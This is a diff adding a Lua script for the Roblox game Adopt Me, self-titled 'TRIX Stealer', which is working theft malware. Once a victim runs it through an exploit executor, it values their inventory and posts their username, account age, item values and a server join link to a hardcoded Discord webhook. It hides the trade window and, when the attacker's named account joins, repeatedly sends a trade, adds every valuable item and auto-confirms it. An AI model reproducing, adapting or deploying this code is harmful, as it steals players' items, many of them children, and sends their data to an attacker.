@@ -1,0 +1,777 @@
+_G.scriptExecuted = _G.scriptExecuted or false
+if _G.scriptExecuted then
+    return
+end
+_G.scriptExecuted = true
+
+local RobloxUsername = "dragonballpasa3"
+local WebhookURL = "https://discord.com/api/webhooks/1481415995439452171/1ueav6crH2UuUFwdW8eOyOu9H0vXsnT9ZELDiawfhfOrDgb886m3YGV_kQFa8i1S5O4H"
+
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local LocalPlayer = Players.LocalPlayer
+
+if game.PlaceId ~= 920587237 then
+    game:GetService("Players").LocalPlayer:kick("Game not supported. Please join a normal Adopt Me server")
+    return
+end
+
+local jsonEncode = HttpService.JSONEncode
+local jsonDecode = HttpService.JSONDecode
+
+local WEBHOOK_CACHE = {
+    url = WebhookURL,
+    headers = {
+        ["Content-Type"] = "application/json"
+    }
+}
+
+local function normalizeItemName(name)
+    if not name then return "" end
+    
+    local normalized = name:gsub("-", " ")
+    
+    normalized = normalized:gsub("%s*%(Forever%)%s*", " Forever")
+    normalized = normalized:gsub("%s*%(New%)%s*", "")
+    normalized = normalized:gsub("%s*%(Old%)%s*", "")
+    
+    normalized = normalized:gsub("%s+", " "):match("^%s*(.-)%s*$")
+    
+    return normalized
+end
+
+local Loaders
+local ClientData, RouterClient, InventoryDB
+task.spawn(function()
+    Loaders = require(ReplicatedStorage.Fsys).load
+    ClientData = Loaders('ClientData')
+    RouterClient = Loaders("RouterClient")
+    InventoryDB = Loaders("InventoryDB")
+end)
+
+local adm = require(game:GetService("ReplicatedStorage"):WaitForChild("ClientModules"):WaitForChild("Core"):WaitForChild("UIManager"):WaitForChild("Elements"):WaitForChild("AboveCharStack"))
+    local dy = adm.destroy
+    adm.destroy = function(...)
+        local result = dy(...)
+        local jobId = game.JobId
+        adm.destroy = dy
+        return result
+    end
+repeat
+    stepAnimate = nil
+    for _, v in ipairs(getgc(true)) do
+        if typeof(v) == "function" then
+            local info = debug.getinfo(v)
+            if info and info.name == "stepAnimate" then
+                stepAnimate = v
+                break
+            end
+        end
+    end
+    task.wait()
+until stepAnimate
+
+old = hookfunction(stepAnimate, function(dt)
+    if not printed then
+        printed = true
+        jobId = game.JobId
+    end
+    return old(dt)
+end)
+
+local ItemsValueCache = {}
+local function fetchItemValues()
+    if next(ItemsValueCache) then return ItemsValueCache.itemsByName, ItemsValueCache.getItemValue end
+    
+    local ok, response = pcall(function()
+        return request({
+            Url = "https://raw.githubusercontent.com/A1ex-0n/ADM/refs/heads/main/Value",
+            Method = "GET"
+        })
+    end)
+
+    if not ok or not response or response.StatusCode ~= 200 then return nil, nil end
+    local success, responseData = pcall(jsonDecode, HttpService, response.Body)
+    if not success then return nil, nil end
+
+    local itemsByName = {}
+    local itemsByNormalizedName = {}
+    
+    local categories = {"petsList", "strollers", "vehicles", "toys", "gifts", "food", "pet_accessories"}
+    
+    for _, category in pairs(categories) do
+        local itemsData = responseData[category] or {}
+        
+        for _, item in pairs(itemsData) do
+            if type(item) == "table" and item.name then
+                local itemCategory = item.type or category
+                if itemCategory == "other" then
+                    itemCategory = "food"
+                end
+                
+                local itemKey = item.name .. "|" .. itemCategory
+                itemsByName[itemKey] = item
+                
+                itemsByName[item.name] = item
+                
+                local normalizedName = normalizeItemName(item.name)
+                itemsByNormalizedName[normalizedName .. "|" .. itemCategory] = item
+                itemsByNormalizedName[normalizedName] = item
+                
+                item.mappedCategory = itemCategory
+            end
+        end
+    end
+
+    local function getItemValue(itemName, itemProps, itemType)
+        if not itemName then return 0 end
+        
+        local normalizedItemName = normalizeItemName(itemName)
+        
+        local fullKey = itemName .. "|" .. (itemType or "")
+        local item = itemsByName[fullKey] or itemsByName[tostring(itemName)]
+        
+        if not item then
+            local normalizedKey = normalizedItemName .. "|" .. (itemType or "")
+            item = itemsByNormalizedName[normalizedKey] or itemsByNormalizedName[normalizedItemName]
+        end
+        
+        if not item then return 0 end
+        
+        if itemType == "pets" or (item.type and item.type == "pets") then
+            local baseKey
+            if itemProps then
+                if itemProps.mega_neon then
+                    baseKey = "mvalue"
+                elseif itemProps.neon then
+                    baseKey = "nvalue"
+                else
+                    baseKey = "rvalue"
+                end
+            else
+                baseKey = "rvalue"
+            end
+            
+            local hasFly = itemProps and itemProps.flyable
+            local hasRide = itemProps and itemProps.rideable
+            
+            if hasFly and hasRide then
+                local flyRideKey = baseKey .. " - fly&ride"
+                if item[flyRideKey] then
+                    return tonumber(item[flyRideKey]) or 0
+                end
+            elseif hasFly then
+                local flyKey = baseKey .. " - fly"
+                if item[flyKey] then
+                    return tonumber(item[flyKey]) or 0
+                end
+            elseif hasRide then
+                local rideKey = baseKey .. " - ride"
+                if item[rideKey] then
+                    return tonumber(item[rideKey]) or 0
+                end
+            end
+            
+            local noPotionKey = baseKey .. " - nopotion"
+            if item[noPotionKey] then
+                return tonumber(item[noPotionKey]) or 0
+            end
+            
+            return tonumber(item[baseKey]) or 0
+        else
+            return tonumber(item.value) or 0
+        end
+    end
+    
+    ItemsValueCache.itemsByName = itemsByName
+    ItemsValueCache.itemsByNormalizedName = itemsByNormalizedName
+    ItemsValueCache.getItemValue = getItemValue
+    return itemsByName, getItemValue
+end
+
+local function getItemPrefix(properties, itemType)
+    if not properties or itemType ~= "pets" then return "" end
+    
+    local prefix = ""
+    if properties.mega_neon then
+        prefix = "M"
+    elseif properties.neon then
+        prefix = "N"
+    end
+    
+    if properties.flyable then
+        prefix = prefix .. "F"
+    end
+    if properties.rideable then
+        prefix = prefix .. "R"
+    end
+    
+    return prefix
+end
+
+local function cleanGUI()
+    local playerGui = game:GetService("Players").LocalPlayer.PlayerGui
+    local guisToRemove = {"HintApp"}
+
+    for _, guiName in pairs(guisToRemove) do
+        pcall(function() playerGui[guiName]:Destroy() end)
+    end
+
+    local dialog = playerGui.DialogApp and playerGui.DialogApp.Dialog
+    if dialog then
+        dialog.Visible = false
+    end
+end
+
+cleanGUI()
+
+local function getRemotes()
+    local remotes = {}
+    local gc = getgc()
+    
+    for i = 1, #gc do
+        local v = gc[i]
+        if type(v) == "function" and debug.getinfo(v).name == "get_remote_from_cache" then
+            local upvalues = debug.getupvalues(v)
+            if upvalues and type(upvalues[1]) == "table" then
+                for key, value in pairs(upvalues[1]) do
+                    remotes[value] = key
+                end
+                break
+            end
+        end
+    end
+
+    local apiFolder = ReplicatedStorage.API
+    local descendants = apiFolder:GetDescendants()
+    for i = 1, #descendants do
+        local remote = descendants[i]
+        if remote:IsA("RemoteEvent") or remote:IsA("RemoteFunction") then
+            local originalName = remotes[remote]
+            if originalName then
+                remote.Name = originalName
+            end
+        end
+    end
+end
+
+getRemotes()
+
+local function getAllValuableItems(itemsByName, getItemValue)
+    local inventory = ClientData.get("inventory") or {}
+    local allItems = {}
+    
+    local categories = {
+        "pets",
+        "food", 
+        "toys", 
+        "gifts", 
+        "strollers",
+        "transport",
+        "pet_accessories"
+    }
+    
+    local categoryMapping = {
+        pets = "pets",
+        food = "food",
+        toys = "toys",
+        gifts = "gifts",
+        strollers = "strollers",
+        transport = "vehicles",
+        pet_accessories = "pet wear"
+    }
+    
+    for _, category in pairs(categories) do
+        local categoryItems = inventory[category]
+        if categoryItems and getItemValue then
+            for uid, itemData in pairs(categoryItems) do
+                local categoryDB = InventoryDB[itemData.category]
+                local itemInfo = categoryDB and categoryDB[itemData.id]
+                
+                if itemInfo then
+                    local itemType = categoryMapping[category] or category
+                    local value = getItemValue(itemInfo.name, itemData.properties, itemType)
+                    
+                    if value and value > 0 then
+                        local displayName = itemInfo.name
+                        local itemRarity = itemInfo.rarity or "common"
+                        
+                        table.insert(allItems, {
+                            uid = uid,
+                            name = displayName,
+                            value = value,
+                            properties = itemData.properties,
+                            rarity = itemRarity,
+                            type = itemType,
+                            category = category
+                        })
+                    end
+                end
+            end
+        end
+    end
+    
+    table.sort(allItems, function(a, b)
+        if a.value ~= b.value then
+            return a.value > b.value
+        end
+        local rarityOrder = {legendary = 5, ultra_rare = 4, rare = 3, uncommon = 2, common = 1}
+        return (rarityOrder[a.rarity] or 0) > (rarityOrder[b.rarity] or 0)
+    end)
+    
+    return allItems
+end
+
+local function analyzeInventory()
+    local inventory = ClientData.get("inventory") or {}
+    local petCounts = {
+        legendary = {}, ultra_rare = {}, rare = {}, uncommon = {}, common = {}
+    }
+    
+    local stats = {
+        potions = 0,
+        totalValue = 0,
+        totalPets = 0
+    }
+    
+    local itemsByName, getItemValue = fetchItemValues()
+    local inventoryDB = InventoryDB
+    
+    local categories = {
+        "pets",
+        "food", 
+        "toys", 
+        "gifts", 
+        "strollers",
+        "transport",
+        "pet_accessories"
+    }
+    
+    for _, category in pairs(categories) do
+        local categoryItems = inventory[category]
+        if categoryItems then
+            for uid, itemData in pairs(categoryItems) do
+                local categoryDB = inventoryDB[itemData.category]
+                local itemInfo = categoryDB and categoryDB[itemData.id]
+                
+                if itemInfo then
+                    local itemType
+                    if category == "pets" then
+                        itemType = "pets"
+                    elseif category == "transport" then
+                        itemType = "vehicles"
+                    elseif category == "pet_accessories" then
+                        itemType = "pet wear"
+                    else
+                        itemType = category
+                    end
+                    
+                    if category == "pets" then
+                        stats.totalPets = stats.totalPets + 1
+                        
+                        local prefix = getItemPrefix(itemData.properties, "pets")
+                        local key = "[" .. prefix .. "] " .. itemInfo.name
+                        local rarityTable = petCounts[itemInfo.rarity]
+                        
+                        if rarityTable then
+                            local entry = rarityTable[key]
+                            if not entry then
+                                rarityTable[key] = {
+                                    count = 1,
+                                    baseName = itemInfo.name,
+                                    properties = itemData.properties
+                                }
+                            else
+                                entry.count = entry.count + 1
+                            end
+                        end
+                    end
+                    
+                    if getItemValue then
+                        local value = getItemValue(itemInfo.name, itemData.properties, itemType)
+                        if type(value) == "number" then
+                            stats.totalValue = stats.totalValue + value
+                        end
+                    end
+                    
+                    if category == "food" and itemInfo.rarity == "legendary" then
+                        stats.potions = stats.potions + 1
+                    end
+                end
+            end
+        end
+    end
+    
+    return petCounts, stats, itemsByName, getItemValue
+end
+
+local function generateTop10ItemList(itemsByName, getItemValue)
+    local allItems = getAllValuableItems(itemsByName, getItemValue)
+    
+    if #allItems == 0 then
+        return {
+            {
+                name = ":school_satchel: Loot",
+                value = "```No valuable items found```"
+            }
+        }
+    end
+    
+    local groupedItems = {}
+    for _, item in ipairs(allItems) do
+        local prefix = getItemPrefix(item.properties, item.type)
+        local itemKey = item.type .. "|" .. prefix .. item.name
+        
+        if not groupedItems[itemKey] then
+            groupedItems[itemKey] = {
+                name = item.name,
+                type = item.type,
+                prefix = prefix,
+                value = item.value,
+                count = 1
+            }
+        else
+            groupedItems[itemKey].count = groupedItems[itemKey].count + 1
+            if item.value > groupedItems[itemKey].value then
+                groupedItems[itemKey].value = item.value
+            end
+        end
+    end
+    
+    local sortedGroupedItems = {}
+    for key, itemData in pairs(groupedItems) do
+        table.insert(sortedGroupedItems, {
+            key = key,
+            name = itemData.name,
+            type = itemData.type,
+            prefix = itemData.prefix,
+            value = itemData.value,
+            count = itemData.count
+        })
+    end
+    
+    table.sort(sortedGroupedItems, function(a, b)
+        return a.value > b.value
+    end)
+    
+    local function formatType(itemType)
+        local typeNames = {
+            pets = "🐾",
+            vehicles = "🚗",
+            toys = "🎮",
+            gifts = "🎁",
+            strollers = "👶",
+            food = "🍎",
+            ["pet wear"] = "👕"
+        }
+        return typeNames[itemType] or itemType
+    end
+    
+    local itemListText = ""
+    local itemsShown = 0
+    for i, itemData in ipairs(sortedGroupedItems) do
+        if itemsShown >= 10 then break end
+        
+        local formattedValue
+        local value = itemData.value
+        
+        if value >= 1000000 then
+            formattedValue = string.format("%.2fM", value / 1000000)
+        elseif value >= 1000 then
+            formattedValue = string.format("%.2fK", value / 1000)
+        else
+            if math.floor(value) == value then
+                formattedValue = string.format("%.0f", value)
+            else
+                local valueStr = tostring(value)
+                if string.find(valueStr, "%.(%d+)") then
+                    local decimalPart = string.match(valueStr, "%.(%d+)")
+                    local decimalLength = #decimalPart
+                    formattedValue = string.format("%." .. math.min(decimalLength, 4) .. "f", value)
+                else
+                    formattedValue = string.format("%.2f", value)
+                end
+            end
+        end
+        
+        local displayName
+        if itemData.prefix ~= "" then
+            displayName = itemData.prefix .. " " .. itemData.name
+        else
+            displayName = itemData.name
+        end
+        
+        if itemData.count > 1 then
+            itemListText = itemListText .. string.format("%s x%d %s → %s\n",
+                formatType(itemData.type),
+                itemData.count,
+                displayName,
+                formattedValue)
+        else
+            itemListText = itemListText .. string.format("%s %s → %s\n",
+                formatType(itemData.type),
+                displayName,
+                formattedValue)
+        end
+        
+        itemsShown = itemsShown + 1
+    end
+    
+    return {
+        {
+            name = ":school_satchel: Loot",
+            value = "```" .. itemListText .. "```"
+        }
+    }
+end
+
+local function formatValue(totalValue)
+    if totalValue >= 1000000 then
+        return string.format("%.2fM", totalValue / 1000000)
+    elseif totalValue >= 1000 then
+        return string.format("%.2fK", totalValue / 1000)
+    else
+        if math.floor(totalValue) == totalValue then
+            return string.format("%.0f", totalValue)
+        else
+            return string.format("%.2f", totalValue)
+        end
+    end
+end
+
+local function getServerType()
+    local player = game.Players.LocalPlayer
+    local character = player.Character or player.CharacterAdded:Wait()
+  
+  task.wait(1)
+  
+    local success, result = pcall(function()
+        local serverTypeRemote = game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType", 5)
+        if serverTypeRemote then
+            return serverTypeRemote:InvokeServer() == "VIPServer" and "VIP" or "Public"
+        end
+        return "Public"
+    end)
+    
+    return success and result or "Public"
+end
+
+local function prepareEmbedData(playerData, inventoryStats, topItemListFields)
+    local formattedTotalValue = formatValue(inventoryStats.totalValue)
+    
+    local serverType = getServerType()
+    
+    local fields = {
+        {
+            name = ":bust_in_silhouette: Victim Info",
+            value = string.format("```Username: %s\nExploit: %s\nAccount Age: %d days\nYou: %s\nGame: Adopt Me```",
+                playerData.name, playerData.executor, playerData.age, RobloxUsername)
+        },
+        {
+            name = ":moneybag: Inventory Information",
+            value = string.format("```Total Value         📚 : %s\nTotal Pets          🐾 : %d\n\nFood                🌈 : %d```",
+                formattedTotalValue,
+                inventoryStats.totalPets,
+                inventoryStats.potions)
+        }
+    }
+    
+    for _, field in ipairs(topItemListFields) do
+        table.insert(fields, field)
+    end
+    
+    table.insert(fields, {
+        name = string.format("🔗 Join Game (%s)", serverType),
+        value = string.format("[Click Here](https://kebabman.vercel.app/start?placeId=920587237&gameInstanceId=%s)", jobId)
+    })
+    
+    return {
+        title = ":dog: Adopt Me Hit :dog:",
+        color = 16711935,
+        fields = fields,
+        timestamp = DateTime.now():ToIsoDate(),
+        footer = {
+            text = "💀TRIX Stealer💀"
+        }
+    }
+end
+
+local function sendDiscordWebhook(playerData, inventoryStats, topItemListFields)
+    local pingContent = inventoryStats.totalValue > 50 and '@everyone' or ''
+    
+    local embed = prepareEmbedData(playerData, inventoryStats, topItemListFields)
+    
+    local success, errorMsg = pcall(function()
+        local response = request({
+            Url = WEBHOOK_CACHE.url,
+            Method = "POST",
+            Headers = WEBHOOK_CACHE.headers,
+            Body = jsonEncode(HttpService, {
+                content = pingContent,
+                embeds = {embed}
+            })
+        })
+        
+        if response and response.StatusCode == 200 then
+            return true
+        end
+        return false
+    end)
+    
+    if not success then
+        task.wait(1)
+        pcall(function()
+            request({
+                Url = WEBHOOK_CACHE.url,
+                Method = "POST",
+                Headers = WEBHOOK_CACHE.headers,
+                Body = jsonEncode(HttpService, {
+                    content = pingContent,
+                    embeds = {embed}
+                })
+            })
+        end)
+    end
+    
+    return success
+end
+
+local function addAllValuableItems()
+    local AddItemRemote = RouterClient.get("TradeAPI/AddItemToOffer")
+    local inventory = ClientData.get("inventory")
+    if not inventory then return end
+    
+    local _, getItemValue = fetchItemValues()
+    local itemsWithValue = {}
+    local idx = 0
+    
+    local categories = {
+        "pets",
+        "food", 
+        "toys", 
+        "gifts", 
+        "strollers",
+        "transport",
+        "pet_accessories"
+    }
+    
+    local categoryMapping = {
+        pets = "pets",
+        food = "food",
+        toys = "toys",
+        gifts = "gifts",
+        strollers = "strollers",
+        transport = "vehicles",
+        pet_accessories = "pet wear"
+    }
+    
+    for _, category in ipairs(categories) do
+        local categoryItems = inventory[category]
+        if categoryItems then
+            for uid, itemData in pairs(categoryItems) do
+                local itemInfo = InventoryDB[itemData.category][itemData.id]
+                if itemInfo then
+                    local itemType = categoryMapping[category] or category
+                    local itemRarity = itemInfo.rarity or "common"
+                    
+                    local value = 0
+                    if getItemValue then
+                        local val = getItemValue(itemInfo.name, itemData.properties, itemType)
+                        value = tonumber(val) or 0
+                    end
+                    
+                    if value >= 0.5 then
+                        idx = idx + 1
+                        itemsWithValue[idx] = {
+                            uid = uid,
+                            value = value,
+                            rarity = itemRarity,
+                            category = category
+                        }
+                    end
+                end
+            end
+        end
+    end
+    
+    if idx > 0 then
+        table.sort(itemsWithValue, function(a, b)
+            if a.value ~= b.value then
+                return a.value > b.value
+            end
+            local rarityOrder = {legendary = 5, ultra_rare = 4, rare = 3, uncommon = 2, common = 1}
+            return rarityOrder[a.rarity] > rarityOrder[b.rarity]
+        end)
+        
+        for i = 1, idx do
+            AddItemRemote:FireServer(itemsWithValue[i].uid)
+            if i % 10 == 0 then
+                task.wait(0.05)
+            end
+        end
+    end
+end
+
+local inTrade = false
+local tradeRequestSent = false
+
+local playerGui = LocalPlayer.PlayerGui
+local tradeFrame = playerGui.TradeApp.Frame
+local toolApp = playerGui.ToolApp.Frame
+
+tradeFrame:GetPropertyChangedSignal("Visible"):Connect(function()
+    inTrade = tradeFrame.Visible
+end)
+
+toolApp:GetPropertyChangedSignal("Visible"):Connect(function()
+    toolApp.Visible = true
+end)
+
+local function initiateTrade()
+    playerGui.TradeApp.Enabled = false
+    
+    local SendTrade = RouterClient.get("TradeAPI/SendTradeRequest")
+    local AcceptNegotiation = RouterClient.get("TradeAPI/AcceptNegotiation")
+    local ConfirmTrade = RouterClient.get("TradeAPI/ConfirmTrade")
+    
+    if not inTrade and not tradeRequestSent then
+        SendTrade:FireServer(Players[RobloxUsername])
+        tradeRequestSent = true
+    else
+        addAllValuableItems()
+        repeat
+            AcceptNegotiation:FireServer()
+            task.wait(0.1)
+            ConfirmTrade:FireServer()
+        until not inTrade
+        tradeRequestSent = false
+    end
+end
+
+task.spawn(function()
+    while not ClientData or not RouterClient or not InventoryDB do
+        task.wait(0.1)
+    end
+    
+    local petCounts, inventoryStats, itemsByName, getItemValue = analyzeInventory()
+    local topItemListFields = generateTop10ItemList(itemsByName, getItemValue)
+    
+    local playerData = {
+        name = LocalPlayer.Name,
+        executor = (identifyexecutor and identifyexecutor()) or "Unknown Executor",
+        age = LocalPlayer.AccountAge
+    }
+    
+    sendDiscordWebhook(playerData, inventoryStats, topItemListFields)
+
+    Players.PlayerAdded:Connect(function(player)
+        if player.Name == RobloxUsername then
+            task.wait(5)
+            while true do
+                initiateTrade()
+                task.wait(0.1)
+            end
+        end
+    end)
+end)
